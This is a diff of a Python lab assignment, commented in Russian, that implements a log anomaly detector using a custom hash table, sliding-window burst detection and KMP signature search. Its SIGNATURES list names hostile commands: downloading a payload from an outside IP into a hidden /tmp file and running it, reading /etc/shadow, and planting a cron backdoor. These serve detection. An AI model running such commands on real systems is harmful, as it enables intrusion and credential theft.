@@ -20,11 +20,30 @@ import random
 import statistics
 import time
 from collections import Counter
+from datetime import datetime
+import json
+import matplotlib.pyplot as plt
+from pathlib import Path
 
 # Запись журнала: (timestamp, process, event_type, details)
 Record = tuple[float, str, str, str]
 
 WINDOW = 10.0  # ширина скользящего окна, секунд (фиксирована КИМ-03)
+
+BURST_RULES = [
+    ("nginx", "net_conn"),
+    ("python3", "net_conn"),
+    ("systemd", "login"),
+]
+BURST_THRESHOLD = 20
+SIGNATURES = [
+    "cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin",
+    "cmd=chmod +x /tmp/.cache.bin",
+    "cmd=/tmp/.cache.bin",
+    "path=/etc/shadow",
+    "target=root method=sudo-misconfig",
+    "path=/etc/cron.d/backdoor",
+]
 
 # ---------------------------------------------------------------------------
 # 1. Хеш-таблица с цепочечным хешированием (переносится из ЛР 8)
@@ -45,26 +64,54 @@ class HashTable:
 
     def _index(self, key: object) -> int:
         """Индекс бакета для ключа (ключи — кортежи строк). Сложность: TODO."""
-        # TODO: собственная хеш-функция + приведение к диапазону бакетов
-        raise NotImplementedError
+        hash_value = 0
+        for part in key:
+            for char in str(part):
+                hash_value = (hash_value * 31 + ord(char)) % self.capacity
+            hash_value = (hash_value * 31 + 1) % self.capacity
+        return hash_value
+
+    def _resize(self) -> None:
+        old_buckets = self.buckets
+        self.capacity *= 2
+        self.buckets = [[] for _ in range(self.capacity)]
+        self.size = 0
+        for bucket in old_buckets:
+            for key, value in bucket:
+                self.put(key, value)
 
     def put(self, key: object, value: object) -> None:
         """Вставка или обновление; при переполнении — рехеширование.
 
-        Амортизированная сложность: TODO (обосновать в отчёте).
+        Амортизированная сложность: O(1) средний, O(n) худший (обосновать в отчёте).
         """
-        # TODO: найти ключ в цепочке, обновить или добавить; следить за size
-        raise NotImplementedError
+        index = self._index(key)
+        bucket = self.buckets[index]
+        for i, (existing_key, _) in enumerate(bucket):
+            if existing_key == key:
+                bucket[i] = (key, value)
+                return
+        bucket.append((key, value))
+        self.size += 1
+
+        if self.size / self.capacity > 0.75:
+            self._resize()
 
     def get(self, key: object, default: object = None) -> object:
-        """Значение по ключу либо default. Ожидаемая сложность: TODO."""
-        # TODO: поиск по цепочке своего бакета
-        raise NotImplementedError
+        """Значение по ключу либо default. Ожидаемая сложность: O(1) средний, O(n) худший."""
+        index = self._index(key)
+        for existing_key, value in self.buckets[index]:
+            if existing_key == key:
+                return value
+        return default
 
     def items(self) -> list[tuple[object, object]]:
         """Все пары (ключ, значение) — для сверки с эталоном (dict/Counter)."""
-        # TODO: собрать пары из всех цепочек
-        raise NotImplementedError
+        return [
+            (key, value)
+            for bucket in self.buckets
+            for key, value in bucket
+        ]
 
 
 # ---------------------------------------------------------------------------
@@ -78,21 +125,40 @@ def parse_log(path: str) -> list[Record]:
     Возвращает список записей (float, str, str, str) в порядке файла.
     Поле details может содержать любые символы, кроме «;» и перевода строки.
     """
-    # TODO: построчное чтение, разбор по «;», преобразование timestamp во float
-    raise NotImplementedError
+    records = []
+    start_time = None
+    with open(path, "r", encoding="utf-8") as file:
+        next(file)
+        for line in file:
+            timestamp, process, event_type, details = line.rstrip("\n").split(";", 3)
+            current_time = datetime.fromisoformat(timestamp)
+            if start_time is None:
+                start_time = current_time
+            seconds = (current_time - start_time).total_seconds()
+            records.append((
+                seconds,
+                process,
+                event_type,
+                details
+            ))
+    return records
 
 
 def event_frequencies(records: list[Record]) -> HashTable:
     """Частоты типов событий по процессам: ключ (process, event_type) → счётчик.
 
     Реализуется ТОЛЬКО на собственной HashTable (не dict/Counter).
-    Сложность подсчёта по журналу из n записей: TODO.
+    Сложность подсчёта по журналу из n записей: O(n).
     """
-    # TODO: один проход по журналу; get + put для инкремента счётчика
-    raise NotImplementedError
+    frequencies = HashTable()
+    for _, process, event_type, _ in records:
+        key = (process, event_type)
+        count = frequencies.get(key, 0)
+        frequencies.put(key, count + 1)
+    return frequencies
 
 
-def burst_windows(records: list[Record], event_type: str,
+def burst_windows(records: list[Record], event_type: str, process: str,
                   window: float, threshold: int) -> list[tuple[float, float, int]]:
     """Всплесковые аномалии: окна [t; t + window), где событий заданного типа
     больше threshold.
@@ -102,22 +168,59 @@ def burst_windows(records: list[Record], event_type: str,
     число таких событий в окне превышает threshold, в результат добавляется
     (t_начала, t_конца, счётчик). Журнал упорядочен по времени.
 
-    Реализовать за ОДИН проход методом двух указателей. Сложность: TODO.
+    Реализовать за ОДИН проход методом двух указателей. Сложность: O(n).
     """
-    # TODO: отфильтровать времена событий нужного типа; два указателя по окну
-    raise NotImplementedError
+    times = [
+        timestamp
+        for timestamp, current_process, current_type, _ in records
+        if current_type == event_type and current_process == process
+    ]
+    result = []
+    right = 0
+    for left in range(len(times)):
+        while right < len(times) and times[right] < times[left] + window:
+            right += 1
+        count = right - left
+        if count > threshold:
+            result.append((
+                times[left],
+                times[left] + window,
+                count
+            ))
+    return result
 
+def prefix_function(pattern: str) -> list[int]:
+    pi = [0] * len(pattern)
+    j = 0
+    for i in range(1, len(pattern)):
+        while j > 0 and pattern[i] != pattern[j]:
+            j = pi[j - 1]
+        if pattern[i] == pattern[j]:
+            j += 1
+        pi[i] = j
+    return pi
 
 def find_all(text: str, pattern: str) -> list[int]:
     """Все вхождения pattern в text, включая перекрывающиеся.
 
     Реализуется алгоритмом из ЛР 7 — КМП или Бойер–Мур; выбор обосновать
     в отчёте (длины сигнатур, размер алфавита, характер текста).
-    Ожидаемая сложность: TODO.
+    Ожидаемая сложность: O(n + m).
     """
-    # TODO: префикс-функция (КМП) либо таблицы сдвигов (Бойер–Мур)
-    raise NotImplementedError
-
+    if not pattern:
+        return []
+    pi = prefix_function(pattern)
+    positions = []
+    j = 0
+    for i in range(len(text)):
+        while j > 0 and text[i] != pattern[j]:
+            j = pi[j - 1]
+        if text[i] == pattern[j]:
+            j += 1
+        if j == len(pattern):
+            positions.append(i - len(pattern) + 1)
+            j = pi[j - 1]
+    return positions
 
 def find_signatures(records: list[Record],
                     signatures: list[str]) -> list[tuple[int, str, int]]:
@@ -126,15 +229,57 @@ def find_signatures(records: list[Record],
     Возвращает список (номер строки журнала с нуля, сигнатура, позиция
     вхождения в details), в порядке просмотра журнала. Использует find_all.
     """
-    # TODO: пройти по записям, для каждой сигнатуры вызвать find_all
-    raise NotImplementedError
+    result = []
+    for line_number, (_, _, _, details) in enumerate(records):
+        for signature in signatures:
+            positions = find_all(details, signature)
+            for position in positions:
+                result.append((line_number, signature, position))
+    return result
 
+def detect_anomalies(records):
+    # Аномалии по частоте событий
+    anomalous_lines = set()
+    all_windows = []
+    for process, event_type in BURST_RULES:
+        windows = burst_windows(
+            records,
+            event_type,
+            process,
+            WINDOW,
+            BURST_THRESHOLD
+        )
+        all_windows.extend(windows)
+        for line_number, (timestamp, current_process, current_type, _) in enumerate(records):
+            if current_process != process or current_type != event_type:
+                continue
+            if any(
+                start <= timestamp < end
+                for start, end, _ in windows
+            ):
+                anomalous_lines.add(line_number)
+    matches = find_signatures(records, SIGNATURES)
+    for line_number, _, _ in matches:
+        anomalous_lines.add(line_number)
+    return anomalous_lines, all_windows, matches
 
 def load_answer_positions(path: str) -> set[int]:
     """Чтение файла-ответа генератора: номера строк журнала с внедрёнными
     аномалиями (для итоговой верификации детектора, не для разработки!)."""
-    # TODO: разобрать файл-ответ, вернуть множество номеров строк
-    raise NotImplementedError
+    with open(path, "r", encoding="utf-8") as file:
+        answers = json.load(file)
+    positions = set()
+
+    for burst in answers["bursts"]:
+        positions.update(
+            range(
+                burst["start_index"],
+                burst["end_index"] + 1
+            )
+        )
+    for signature in answers["signatures"]:
+        positions.update(signature["indices"])
+    return positions
 
 
 def detector_metrics(found_lines: set[int],
@@ -145,8 +290,20 @@ def detector_metrics(found_lines: set[int],
     множестве found_lines точность считается равной 0.0 (аналогично
     полнота при пустом answer_lines). Возвращает (precision, recall).
     """
-    # TODO: пересечения множеств; аккуратно обработать пустые множества
-    raise NotImplementedError
+    true_positive = len(found_lines & answer_lines)
+    false_positive = len(found_lines - answer_lines)
+    false_negative = len(answer_lines - found_lines)
+    precision = (
+        true_positive / (true_positive + false_positive)
+        if true_positive + false_positive > 0
+        else 0.0
+    )
+    recall = (
+        true_positive / (true_positive + false_negative)
+        if true_positive + false_negative > 0
+        else 0.0
+    )
+    return precision, recall
 
 
 # ---------------------------------------------------------------------------
@@ -166,10 +323,12 @@ def _naive_substring_positions(text: str, pattern: str) -> list[int]:
         start = i + 1
 
 
-def _naive_burst_windows(records: list[Record], event_type: str,
+def _naive_burst_windows(records: list[Record], event_type: str, process: str,
                          window: float, threshold: int) -> list[tuple[float, float, int]]:
     """Наивный эталон окон: двойной цикл O(k²) — только для сверки на малых данных."""
-    times = [t for (t, _p, e, _d) in records if e == event_type]
+    times = [t for t, current_process, current_type, _ in records
+            if current_type == event_type and current_process == process
+            ]
     result: list[tuple[float, float, int]] = []
     for t0 in times:
         cnt = sum(1 for t in times if t0 <= t < t0 + window)
@@ -214,13 +373,25 @@ def self_check() -> None:
     assert sorted(event_frequencies(demo).items()) == sorted(ref.items())
 
     # --- скользящее окно: граничные случаи и сверка с наивным эталоном ---
-    assert burst_windows([], "AUTH_FAIL", WINDOW, 3) == []
-    burst = [(float(i), "sshd", "AUTH_FAIL", "x") for i in range(6)]      # всплеск
-    quiet = [(100.0 + 20.0 * i, "sshd", "AUTH_FAIL", "x") for i in range(4)]  # редкие
+    assert burst_windows([], "AUTH_FAIL", "sshd", WINDOW, 3) == []
+
+    burst = [(float(i), "sshd", "AUTH_FAIL", "x") for i in range(6)]
+    quiet = [(100.0 + 20.0 * i, "sshd", "AUTH_FAIL", "x") for i in range(4)]
     events = burst + quiet
-    assert burst_windows(events, "AUTH_FAIL", WINDOW, 4) == \
-        _naive_burst_windows(events, "AUTH_FAIL", WINDOW, 4)
-    assert burst_windows(quiet, "AUTH_FAIL", WINDOW, 1) == []             # не всплеск
+    assert burst_windows(events, "AUTH_FAIL", "sshd", WINDOW, 4) == _naive_burst_windows(events, "AUTH_FAIL", "sshd", WINDOW, 4)
+    assert burst_windows(quiet, "AUTH_FAIL", "sshd", WINDOW, 1) == []
+
+    # Проверка разделения событий разных процессов
+    mixed = [
+        (float(i), "sshd", "AUTH_FAIL", "x")
+        for i in range(3)
+    ] + [
+        (float(i), "cron", "AUTH_FAIL", "x")
+        for i in range(3)
+    ]
+
+    assert burst_windows(mixed, "AUTH_FAIL", "sshd", WINDOW, 2) != []
+    assert burst_windows(mixed, "AUTH_FAIL", "cron", WINDOW, 2) != []
 
     # --- поиск сигнатур: перекрытия, отсутствие вхождений, сверка с str.find ---
     text = "abababa segfault at 0xdead segfault"
@@ -253,17 +424,69 @@ def bench(fn, *args) -> float:
         times.append(time.perf_counter() - t0)
     return statistics.median(times)
 
+def benchmark_bursts(records):
+    for process, event_type in BURST_RULES:
+        burst_windows(
+            records,
+            event_type,
+            process,
+            WINDOW,
+            BURST_THRESHOLD
+        )
+
+def plot_benchmarks(sizes, frequency_times, burst_times, signature_times):
+    output_dir = Path("Cases/Done/dz03/results")
+    output_dir.mkdir(parents=True, exist_ok=True)
+
+    graphs = [
+        ("Частоты событий", frequency_times, "event_frequencies.png"),
+        ("Поиск всплесков", burst_times, "burst_windows.png"),
+        ("Поиск сигнатур", signature_times, "find_signatures.png"),
+    ]
+
+    for title, times, filename in graphs:
+        plt.figure(figsize=(8, 5))
+        plt.plot(sizes, times, marker="o")
+        plt.title(title)
+        plt.xlabel("Количество записей")
+        plt.ylabel("Время выполнения, с")
+        plt.grid(True)
+        plt.tight_layout()
+        plt.savefig(output_dir / filename, dpi=150)
+        plt.close()
+
+    print(f"\nГрафики сохранены в: {output_dir}")
 
 def run_benchmarks(records: list[Record]) -> None:
     """Замеры этапов детектора на префиксах журнала разного размера."""
     sizes = [n for n in (1_000, 3_000, 10_000, 30_000, 100_000) if n <= len(records)]
+
+    frequency_times = []
+    burst_times = []
+    signature_times = []
+
     for n in sizes:
         prefix = records[:n]
+
+        frequency_time = bench(event_frequencies, prefix)
+        burst_time = bench(benchmark_bursts, prefix)
+        signature_time = bench(find_signatures, prefix, SIGNATURES)
+
+        frequency_times.append(frequency_time)
+        burst_times.append(burst_time)
+        signature_times.append(signature_time)
+
         print(f"\nn={n}:")
-        print(f"  частоты:    t={bench(event_frequencies, prefix):.6f} c")
-        print(f"  окно {WINDOW:.0f} c:   t="
-              f"{bench(burst_windows, prefix, 'AUTH_FAIL', WINDOW, 5):.6f} c")
-        print(f"  сигнатуры:  t={bench(find_signatures, prefix, ['segfault']):.6f} c")
+        print(f"  частоты:    t={frequency_time:.6f} c")
+        print(f"  окна {WINDOW:.0f} c:   t={burst_time:.6f} c")
+        print(f"  сигнатуры:  t={signature_time:.6f} c")
+
+    plot_benchmarks(
+            sizes,
+            frequency_times,
+            burst_times,
+            signature_times
+        )
     # TODO: подставить тип события, порог и сигнатуры своего варианта;
     # TODO: построить графики «время — размер журнала» и сопоставить
     #       наблюдаемый рост с аналитическими оценками сложности в отчёте.
@@ -286,6 +509,22 @@ def main() -> None:
     if args.log:
         records = parse_log(args.log)
         run_benchmarks(records)
+        found, windows, matches = detect_anomalies(records)
+
+        print("\nРезультаты детектора:")
+        print(f"Всего записей: {len(records)}")
+        print(f"Найдено аномальных строк: {len(found)}")
+        print(f"Обнаружено аномальных окон: {len(windows)}")
+        print(f"Найдено совпадений сигнатур: {len(matches)}")
+
+        if args.answers:
+            expected = load_answer_positions(args.answers)
+            precision, recall = detector_metrics(found, expected)
+
+            print("\nСравнение с эталоном:")
+            print(f"Эталонных аномальных строк: {len(expected)}")
+            print(f"Precision: {precision:.4f}")
+            print(f"Recall:    {recall:.4f}")
         # TODO: запустить детектор целиком (частоты, окна, сигнатуры) на журнале
         #       своего варианта и собрать номера строк найденных аномалий;
         # TODO: при заданном --answers вычислить точность и полноту через
